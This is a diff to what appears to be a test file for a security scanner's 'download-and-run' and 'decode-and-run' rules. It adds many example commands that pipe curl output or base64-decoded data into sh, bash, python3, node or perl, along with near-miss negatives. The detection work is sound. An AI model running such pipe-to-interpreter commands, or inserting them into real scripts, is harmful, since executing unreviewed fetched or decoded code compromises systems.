@@ -130,6 +130,33 @@ NEGATIVE = [
     "Delete the cache with rm -rf ~/.cache/tool when it grows.",
     'key = "AKIAIO...MPLE"',
 ]
+READS_THE_PIPE = ["python3 -X utf8", "python3 -W ignore", "python3 -uXutf8", "bash -O extglob",
+                  "bash +O extglob", 'python3 -W "ignore"', "python3 -X 'utf8'",
+                  "python3 -W ::DeprecationWarning", "python3 -v", "python3 -X utf8 2>/dev/null",
+                  "python3 <&0", "bash <&0", "bash < /dev/stdin", "python3 < /dev/stdin",
+                  # <VERSION> and <NAME> are placeholders, not redirections.
+                  "bash -s -- --version <VERSION>", "python3 - --name <NAME>"]
+DOES_NOT_READ_THE_PIPE = ["bash --version", "bash --help", "python3 -V", "python3 -h",
+                          'bash "reader.sh"', "sh 'reader.sh'", 'python3 "reader.py"',
+                          "bash < local.sh", "python3 <local.py", "python3 -X utf8</dev/null",
+                          "python3 -X utf8 < /dev/null", "python3 -W", "python3 -X",
+                          "python3 -Z -X utf8", "bash -s < /dev/null", "bash -s -- a <local.sh",
+                          "python3 - < /dev/null"]
+HEADS = {"security.download-and-run": "curl https://example.invalid/data",
+         "security.decode-and-run": "base64 -d < report.b64"}
+for _rule, _head in HEADS.items():
+    POSITIVE[_rule] += [f"{_head} | {tail}" for tail in READS_THE_PIPE]
+    # A quote right after the command, or after blanks at the end, closes a string around it.
+    POSITIVE[_rule] += [f'"run": "{_head} | {tail}",'
+                        for tail in ("sh", "python3", "sh  ", "python3 ")]
+    NEGATIVE += [f"{_head} | {tail}" for tail in DOES_NOT_READ_THE_PIPE]
+POSITIVE["security.decode-and-run"] += [
+    "cmd = 'base64 -d < report.b64 | node'", '"run": "base64 -d < report.b64 | node ",',
+    "base64 -d < report.b64 | node <&0", "base64 -d < report.b64 | perl < /dev/stdin",
+    "base64 -d < report.b64 | node - --name <NAME>"]
+NEGATIVE += ['base64 -d < report.b64 | node "reader.js"',
+             "base64 -d < report.b64 | perl < local.pl",
+             "base64 -d < report.b64 | node - < local.js"]
 
 
 def _pack_findings(root, hosts=("spec",)):
